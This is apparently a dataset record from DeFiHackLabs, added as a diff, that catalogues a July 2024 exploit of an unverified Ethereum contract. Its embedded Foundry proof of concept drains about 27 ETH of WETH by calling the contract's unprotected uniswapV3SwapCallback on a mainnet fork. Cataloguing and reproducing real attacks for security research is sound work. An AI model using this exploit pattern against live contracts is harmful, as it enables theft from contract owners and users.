@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20240701_unverifiedco",
+  "slug": "unverifiedcontr_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "UnverifiedContr_0x452E25",
+  "attack_date": "2024-07-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "UnverifiedContr_0x452E25 - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: MIT\n// This contract is not verified\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~27 ETH\n// TX : https://etherscan.io/tx/0x1194e1d6085885ce054a7ff8cd3cd0c3fa308ec87e4ccde8dd0549842fef4f1b\n// Attacker : https://etherscan.io/address/0xabee16e74dd268105f166c27a847edc2b8e7cc4e\n// Attack Contract : https://etherscan.io/address/0x27b27842771df79af6a69795f6fca0948c8333c0\n// GUY : https://x.com/SlowMist_Team/status/1808334870650970514\n\ninterface IVictime {\n    function uniswapV3SwapCallback(int256 amount0Delta, int256 amount1Delta, bytes memory data) external;\n}\n\ncontract XXXExploit is Test {\n    address victime_ = address(0x452E253EeB3Bb16e40337D647c01b6c910Aa84B3);\n    IERC20 weth_ = IERC20(payable(address(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2)));\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 20_223_094);\n    }\n\n    function testExploit() public {\n        bytes memory data = abi.encode(bool(true), address(weth_));\n        IVictime(victime_).uniswapV3SwapCallback(27_349_000_000_000_000_000, 27_349_000_000_000_000_000, data);\n        emit log_named_decimal_uint(\"profit = \", weth_.balanceOf(address(this)), 18);\n    }\n\n    receive() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-07/UnverifiedContr_0x452E25_exp.sol",
+    "is_unlisted": true
+  }
+}
